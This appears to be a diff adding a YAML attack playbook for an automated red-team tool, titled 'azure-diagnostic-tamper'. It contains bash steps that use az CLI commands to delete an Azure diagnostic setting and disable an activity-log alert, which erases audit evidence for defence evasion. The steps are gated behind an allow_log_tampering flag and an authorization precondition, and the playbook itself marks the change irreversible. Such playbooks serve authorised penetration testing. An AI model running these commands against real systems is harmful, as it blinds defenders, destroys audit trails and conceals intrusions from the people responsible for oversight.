@@ -1,0 +1,86 @@
+id: azure-diagnostic-tamper
+match:
+  asset_type:
+    - service
+  prior_state:
+    - target-authorization-confirmed
+    - cloud-provider
+vars:
+  - allow_log_tampering
+  - azure_resource_id
+  - azure_diagnostic_setting
+  - azure_alert
+  - azure_rg
+notes: "Last-resort Azure audit-evidence tampering for {azure_resource_id}, gated by the allow_log_tampering config flag (default false). With the gate off every step prints log_tampering=gated and exits 0 without running a provider command. With the gate on it deletes diagnostic setting {azure_diagnostic_setting} and disables activity-log alert {azure_alert} in {azure_rg}. N5. No LLM calls."
+noise: 5
+entry: admin
+produces:
+  - persistence
+reversible: false
+preconditions:
+  - allow-log-tampering-enabled
+  - caller-holds-admin-role
+steps:
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        gate="{allow_log_tampering}"
+        if [ "$gate" != "true" ]; then
+          echo "log_tampering=gated allow_log_tampering=$gate step=pre-state"
+          exit 0
+        fi
+        echo "log_tampering=enabled"
+        count=$(az monitor diagnostic-settings list --resource {azure_resource_id} --query 'length(value)' -o tsv 2>/dev/null)
+        echo "diagnostic_settings=$count"
+        unset count
+    needs_llm: false
+    timeout_seconds: 45
+    continue_on_error: true
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        gate="{allow_log_tampering}"
+        if [ "$gate" != "true" ]; then
+          echo "log_tampering=gated allow_log_tampering=$gate step=diagnostic-setting"
+          exit 0
+        fi
+        if az monitor diagnostic-settings delete --name {azure_diagnostic_setting} --resource {azure_resource_id} -o none >/dev/null 2>&1; then
+          echo "diagnostic_setting_deleted name={azure_diagnostic_setting}"
+        else
+          echo "diagnostic_setting_delete=denied name={azure_diagnostic_setting}"
+        fi
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        gate="{allow_log_tampering}"
+        if [ "$gate" != "true" ]; then
+          echo "log_tampering=gated allow_log_tampering=$gate step=alert"
+          exit 0
+        fi
+        if az monitor activity-log alert update --name {azure_alert} --resource-group {azure_rg} --enabled false -o none >/dev/null 2>&1; then
+          echo "activity_log_alert=disabled name={azure_alert}"
+        else
+          echo "activity_log_alert=denied name={azure_alert}"
+        fi
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        gate="{allow_log_tampering}"
+        if [ "$gate" != "true" ]; then
+          echo "log_tampering=gated allow_log_tampering=$gate step=verify"
+          exit 0
+        fi
+        echo "cloud_tamper_verify=scripted"
+    needs_llm: false
+    timeout_seconds: 20
+    continue_on_error: false
